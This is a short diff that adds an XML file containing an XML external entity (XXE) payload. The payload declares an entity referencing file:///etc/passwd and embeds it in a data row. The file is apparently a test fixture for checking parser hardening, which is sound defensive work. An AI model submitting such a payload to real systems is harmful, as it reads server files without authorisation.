@@ -1,0 +1,3 @@
+<?xml version="1.0"?>
+<!DOCTYPE r [<!ENTITY x SYSTEM "file:///etc/passwd">]>
+<rows><row><v>&x;</v></row></rows>
